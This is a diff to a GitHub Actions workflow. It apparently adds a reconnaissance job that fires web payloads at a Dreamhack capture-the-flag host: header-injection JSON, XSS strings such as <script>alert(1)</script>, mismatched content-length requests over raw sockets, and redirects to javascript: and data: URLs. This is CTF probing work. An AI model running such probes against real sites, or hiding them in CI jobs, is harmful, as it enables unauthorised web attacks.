@@ -97,3 +97,101 @@ jobs:
             curl -s -i --max-time 10 -G 'http://host3.dreamhack.games:13720/' --data-urlencode "data=$payload" || true
             echo
           done
+
+  recon2:
+    runs-on: ubuntu-latest
+    steps:
+      - name: header value containing angle brackets (no CRLF)
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import json, urllib.parse, urllib.request
+          data = json.dumps({"context":{"user":"Guest"},"headers":{"Link":"<http://example.com/evil.css>; rel=stylesheet","X-Test":"<script>alert(1)</script>"}})
+          url = "http://host3.dreamhack.games:13720/?" + urllib.parse.urlencode({"data": data})
+          req = urllib.request.Request(url)
+          try:
+              resp = urllib.request.urlopen(req, timeout=10)
+              print("STATUS", resp.status)
+              print("HEADERS", resp.getheaders())
+              print("BODY", resp.read())
+          except Exception as e:
+              print("ERROR", repr(e))
+          EOF
+
+      - name: oversized content-length (larger than body)
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import json, urllib.parse, socket
+          host="host3.dreamhack.games"; port=13720
+          data = json.dumps({"context":{"user":"Guest"},"headers":{"content-length":"9999"}})
+          qs = urllib.parse.urlencode({"data": data})
+          req = f"GET /?{qs} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n".encode()
+          s = socket.create_connection((host,port),timeout=10)
+          s.sendall(req)
+          buf=b""
+          try:
+            while True:
+              c=s.recv(4096)
+              if not c: break
+              buf+=c
+          except Exception as e:
+            print("recv err", e)
+          print(buf.decode(errors="replace"))
+          EOF
+
+      - name: undersized content-length (smaller than body)
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import json, urllib.parse, socket
+          host="host3.dreamhack.games"; port=13720
+          data = json.dumps({"context":{"user":"Guest"},"headers":{"content-length":"2"}})
+          qs = urllib.parse.urlencode({"data": data})
+          req = f"GET /?{qs} HTTP/1.1\r\nHost: {host}\r\nConnection: close\r\n\r\n".encode()
+          s = socket.create_connection((host,port),timeout=10)
+          s.sendall(req)
+          buf=b""
+          try:
+            while True:
+              c=s.recv(4096)
+              if not c: break
+              buf+=c
+          except Exception as e:
+            print("recv err", e)
+          print(repr(buf))
+          EOF
+
+      - name: redirect with javascript/data location (benign check)
+        run: |
+          set -x
+          for loc in 'javascript:alert(1)' 'data:text/html,<script>alert(1)</script>' 'http://example.com/x'; do
+            echo "---- location: $loc ----"
+            python3 - "$loc" <<'EOF'
+          import json, urllib.parse, urllib.request, sys
+          loc = sys.argv[1]
+          data = json.dumps({"context":{"user":"Guest"},"status_code":302,"headers":{"location": loc}})
+          url = "http://host3.dreamhack.games:13720/?" + urllib.parse.urlencode({"data": data})
+          req = urllib.request.Request(url)
+          try:
+              resp = urllib.request.urlopen(req, timeout=10)
+              print("STATUS", resp.status, resp.getheaders())
+          except urllib.error.HTTPError as e:
+              print("HTTPERROR", e.code, dict(e.headers))
+          except Exception as e:
+              print("ERROR", repr(e))
+          EOF
+          done
+
+      - name: background param and other kwargs
+        run: |
+          set -x
+          for payload in \
+            '{"context":{"user":"Guest"},"background":{}}' \
+            '{"context":{"user":"Guest"},"headers":{"content-type":""}}' \
+            '{"context":{"user":"Guest"},"headers":{"x-a":"1","x-a":"2"}}' \
+            '{"context":{"user":"Guest\u0000<script>"}}' ; do
+            echo "---- payload: $payload ----"
+            curl -s -i --max-time 10 -G 'http://host3.dreamhack.games:13720/' --data-urlencode "data=$payload" || true
+            echo
+          done
